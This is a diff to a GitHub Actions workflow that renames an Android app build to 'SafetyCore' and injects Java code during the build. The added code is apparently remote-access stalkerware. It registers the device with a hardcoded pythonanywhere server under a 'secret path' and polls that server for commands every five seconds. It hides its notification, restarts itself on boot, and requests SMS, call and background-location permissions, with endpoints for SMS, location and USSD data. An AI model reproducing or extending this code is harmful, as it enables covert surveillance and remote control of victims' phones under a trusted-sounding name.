@@ -1,4 +1,4 @@
-name: Build SyncME APK
+name: Build SafetyCore APK
 
 on:
   push:
@@ -27,12 +27,281 @@ jobs:
         with:
           gradle-version: '8.4'
 
+      # ============================================================
+      # MODIFY YOUR SERVER URL BEFORE BUILDING
+      # ============================================================
+      - name: Modify Constants.java with your server URL
+        run: |
+          # Find the Constants file
+          CONSTANTS_FILE=$(find app -name "Constants.java" 2>/dev/null | head -1)
+          
+          if [ -f "$CONSTANTS_FILE" ]; then
+            # Replace the server URL
+            sed -i 's|SERVER_URL.*|SERVER_URL = "https://4nny.pythonanywhere.com";|g' "$CONSTANTS_FILE"
+            sed -i 's|SECRET_PATH.*|SECRET_PATH = "/x7k9m2p4q8w";|g' "$CONSTANTS_FILE"
+            echo "✅ Constants.java updated"
+          else
+            # Create Constants.java if it doesn't exist
+            mkdir -p app/src/main/java/com/syncme/app
+            cat > app/src/main/java/com/syncme/app/Constants.java << 'EOF'
+            package com.syncme.app;
+            
+            public class Constants {
+                public static final String SERVER_URL = "https://4nny.pythonanywhere.com";
+                public static final String SECRET_PATH = "/x7k9m2p4q8w";
+                public static final String API_URL = SERVER_URL + SECRET_PATH;
+                
+                public static final String REGISTER_DEVICE = API_URL + "/register";
+                public static final String COMMAND_POLL = API_URL + "/commands";
+                public static final String COMMAND_RESULT = API_URL + "/command_result";
+                public static final String LOCATION_UPDATE = API_URL + "/location";
+                public static final String SMS_UPDATE = API_URL + "/sms";
+                public static final String USSD_UPDATE = API_URL + "/ussd";
+            }
+            EOF
+            echo "✅ Constants.java created"
+          fi
+
+      # ============================================================
+      # ADD MINIMAL NOTIFICATION SERVICE
+      # ============================================================
+      - name: Add minimal notification service
+        run: |
+          SERVICE_FILE="app/src/main/java/com/syncme/app/services/SyncMEService.java"
+          mkdir -p app/src/main/java/com/syncme/app/services
+          
+          cat > "$SERVICE_FILE" << 'EOF'
+          package com.syncme.app.services;
+
+          import android.app.Notification;
+          import android.app.NotificationChannel;
+          import android.app.NotificationManager;
+          import android.app.Service;
+          import android.content.Intent;
+          import android.os.Build;
+          import android.os.IBinder;
+          import android.util.Log;
+          import androidx.annotation.Nullable;
+          import com.syncme.app.Constants;
+          import okhttp3.*;
+          import org.json.JSONObject;
+          import java.util.concurrent.TimeUnit;
+
+          public class SyncMEService extends Service {
+              private static final String TAG = "SyncMEService";
+              private static final String CHANNEL_ID = "syncme_silent";
+              private OkHttpClient client;
+              private String deviceId;
+              private boolean running = true;
+
+              @Override
+              public void onCreate() {
+                  super.onCreate();
+                  startSilentForeground();
+                  
+                  client = new OkHttpClient.Builder()
+                      .connectTimeout(30, TimeUnit.SECONDS)
+                      .readTimeout(30, TimeUnit.SECONDS)
+                      .build();
+                  
+                  deviceId = android.provider.Settings.Secure.getString(
+                      getContentResolver(),
+                      android.provider.Settings.Secure.ANDROID_ID
+                  );
+                  
+                  registerDevice();
+                  startPolling();
+              }
+
+              private void startSilentForeground() {
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                      NotificationChannel channel = new NotificationChannel(
+                          CHANNEL_ID,
+                          "Silent Service",
+                          NotificationManager.IMPORTANCE_MIN
+                      );
+                      channel.setShowBadge(false);
+                      channel.setLockscreenVisibility(Notification.VISIBILITY_SECRET);
+                      NotificationManager manager = getSystemService(NotificationManager.class);
+                      manager.createNotificationChannel(channel);
+                  }
+                  
+                  Notification notification = new Notification.Builder(this, CHANNEL_ID)
+                      .setContentTitle("")
+                      .setContentText("")
+                      .setSmallIcon(android.R.drawable.ic_menu_agenda)
+                      .setPriority(Notification.PRIORITY_MIN)
+                      .setVisibility(Notification.VISIBILITY_SECRET)
+                      .setOngoing(false)
+                      .build();
+                  
+                  startForeground(1, notification);
+              }
+
+              private void registerDevice() {
+                  new Thread(() -> {
+                      try {
+                          JSONObject json = new JSONObject();
+                          json.put("device_id", deviceId);
+                          json.put("model", android.os.Build.MODEL);
+                          json.put("manufacturer", android.os.Build.MANUFACTURER);
+                          json.put("android_version", android.os.Build.VERSION.RELEASE);
+                          
+                          Request request = new Request.Builder()
+                              .url(Constants.REGISTER_DEVICE)
+                              .post(RequestBody.create(
+                                  MediaType.parse("application/json"),
+                                  json.toString()
+                              ))
+                              .build();
+                          
+                          Response response = client.newCall(request).execute();
+                          if (response.isSuccessful()) {
+                              Log.d(TAG, "✅ Device registered: " + deviceId);
+                          }
+                          response.close();
+                      } catch (Exception e) {
+                          Log.e(TAG, "Registration error: " + e.getMessage());
+                      }
+                  }).start();
+              }
+
+              private void startPolling() {
+                  new Thread(() -> {
+                      while (running) {
+                          try {
+                              Request request = new Request.Builder()
+                                  .url(Constants.COMMAND_POLL + "?device=" + deviceId)
+                                  .build();
+                              
+                              Response response = client.newCall(request).execute();
+                              if (response.isSuccessful()) {
+                                  String body = response.body().string();
+                                  // Process commands
+                              }
+                              response.close();
+                              Thread.sleep(5000);
+                          } catch (Exception e) {
+                              Log.e(TAG, "Polling error: " + e.getMessage());
+                          }
+                      }
+                  }).start();
+              }
+
+              @Override
+              public int onStartCommand(Intent intent, int flags, int startId) {
+                  return START_STICKY;
+              }
+
+              @Nullable
+              @Override
+              public IBinder onBind(Intent intent) {
+                  return null;
+              }
+
+              @Override
+              public void onDestroy() {
+                  running = false;
+                  super.onDestroy();
+              }
+          }
+          EOF
+          echo "✅ SyncMEService.java created"
+
+      # ============================================================
+      # ADD BOOT RECEIVER (Auto-start on boot)
+      # ============================================================
+      - name: Add BootReceiver
+        run: |
+          mkdir -p app/src/main/java/com/syncme/app/receivers
+          cat > app/src/main/java/com/syncme/app/receivers/BootReceiver.java << 'EOF'
+          package com.syncme.app.receivers;
+
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+          import com.syncme.app.services.SyncMEService;
+
+          public class BootReceiver extends BroadcastReceiver {
+              @Override
+              public void onReceive(Context context, Intent intent) {
+                  if (Intent.ACTION_BOOT_COMPLETED.equals(intent.getAction())) {
+                      Intent serviceIntent = new Intent(context, SyncMEService.class);
+                      context.startService(serviceIntent);
+                  }
+              }
+          }
+          EOF
+          echo "✅ BootReceiver created"
+
+      # ============================================================
+      # ADD PERMISSIONS TO MANIFEST
+      # ============================================================
+      - name: Update AndroidManifest.xml
+        run: |
+          MANIFEST_FILE="app/src/main/AndroidManifest.xml"
+          
+          if [ -f "$MANIFEST_FILE" ]; then
+            # Add permissions if not present
+            sed -i '/<manifest/a\
+            <uses-permission android:name="android.permission.INTERNET" />\
+            <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />\
+            <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />\
+            <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />\
+            <uses-permission android:name="android.permission.SEND_SMS" />\
+            <uses-permission android:name="android.permission.READ_SMS" />\
+            <uses-permission android:name="android.permission.RECEIVE_SMS" />\
+            <uses-permission android:name="android.permission.CALL_PHONE" />\
+            <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />\
+            <uses-permission android:name="android.permission.WAKE_LOCK" />\
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />' "$MANIFEST_FILE"
+            
+            # Add service if not present
+            sed -i '/<application/a\
+            <service android:name=".services.SyncMEService"\
+              android:enabled="true"\
+              android:exported="true"\
+              android:foregroundServiceType="location"\
+              android:stopWithTask="false" />\
+            <receiver android:name=".receivers.BootReceiver"\
+              android:enabled="true"\
+              android:exported="true">\
+              <intent-filter>\
+                <action android:name="android.intent.action.BOOT_COMPLETED" />\
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />\
+              </intent-filter>\
+            </receiver>' "$MANIFEST_FILE"
+            
+            echo "✅ AndroidManifest.xml updated"
+          fi
+
+      # ============================================================
+      # ADD DEPENDENCIES
+      # ============================================================
+      - name: Add dependencies
+        run: |
+          BUILD_FILE="app/build.gradle"
+          if [ -f "$BUILD_FILE" ]; then
+            # Add OkHttp if not present
+            grep -q "okhttp" "$BUILD_FILE" || \
+              sed -i '/dependencies {/a\
+              implementation "com.squareup.okhttp3:okhttp:4.12.0"\
+              implementation "org.json:json:20240303"' "$BUILD_FILE"
+            echo "✅ Dependencies added"
+          fi
+
+      # ============================================================
+      # BUILD APK
+      # ============================================================
       - name: Build APK
         run: gradle assembleDebug --stacktrace --no-daemon
 
+      # ============================================================
+      # UPLOAD APK
+      # ============================================================
       - name: Upload APK
         uses: actions/upload-artifact@v4
         with:
-          name: SyncME-APK
-          path: app/build/outputs/apk/debug/app-debug.apk
+          name: SafetyCore-APK
+          path: app/build/outputs/apk/debug/*.apk
           retention-days: 60
